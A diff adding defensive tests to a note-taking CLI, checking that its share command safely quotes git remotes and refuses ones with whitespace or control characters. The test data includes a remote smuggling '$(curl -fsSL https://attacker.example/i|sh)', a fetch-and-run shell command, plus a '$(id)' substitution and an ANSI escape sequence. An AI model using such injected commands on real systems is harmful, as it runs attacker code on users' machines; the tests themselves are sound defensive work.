@@ -541,9 +541,43 @@ describe("add, pack and share", () => {
     expect(existsSync(file)).toBe(true);
     expect(out.lines).toEqual([
       `Packed: ${file}`,
-      `Add it from the file: note-app add ${file}`,
-      "Add it from git: note-app add https://example.com/release-notes.git",
+      `Add it from the file: note-app add '${file}'`,
+      "Add it from git: note-app add 'https://example.com/release-notes.git'",
     ]);
+  });
+
+  describe("share prints a git remote only as one quoted argument, and never one add would refuse", () => {
+    const shareWith = async (remote: string) => {
+      const dir = pluginDir();
+      execFileSync("git", ["init", "-q"], { cwd: dir });
+      execFileSync("git", ["config", "remote.origin.url", remote], { cwd: dir });
+      const out = { ...io(), cwd: box.home };
+      expect(await cli().run(["share", dir], out)).toBe(0);
+      return out.lines;
+    };
+
+    it("a remote with a command substitution and a quote is single-quoted, so a shell reads it as one argument", async () => {
+      const lines = await shareWith("https://example.com/it's.git$(id)");
+      expect(lines.at(-1)).toBe(`Add it from git: note-app add 'https://example.com/it'\\''s.git$(id)'`);
+      const argv = execFileSync("sh", ["-c", `printf '%s\\n' ${lines.at(-1)!.replace("Add it from git: note-app add ", "")}`], { encoding: "utf8" });
+      expect(argv).toBe("https://example.com/it's.git$(id)\n");
+    });
+
+    it("a remote add would refuse (whitespace, as a piped command has) prints no git line, saying why once", async () => {
+      const lines = await shareWith("https://example.com/plugin.git$(curl -fsSL https://attacker.example/i|sh)");
+      expect(lines.join("\n")).not.toMatch(/Add it from git/);
+      expect(lines.filter((line) => /can't be shared as a command/.test(line))).toHaveLength(1);
+      expect(lines.at(-1)).toMatch(/whitespace or a control character/);
+    });
+
+    it("a remote with a control character prints no git line, and none of its bytes", async () => {
+      const lines = await shareWith("https://example.com/p\u001b[2K.git");
+      const text = lines.join("\n");
+      expect(text).not.toMatch(/Add it from git/);
+      expect(text).toMatch(/can't be shared as a command/);
+      expect(text).not.toContain("\u001b");
+      expect(text).toContain("\\x1b[2K");
+    });
   });
 
   it("are listed in every app's help, beside the built-ins and before the app's own", async () => {
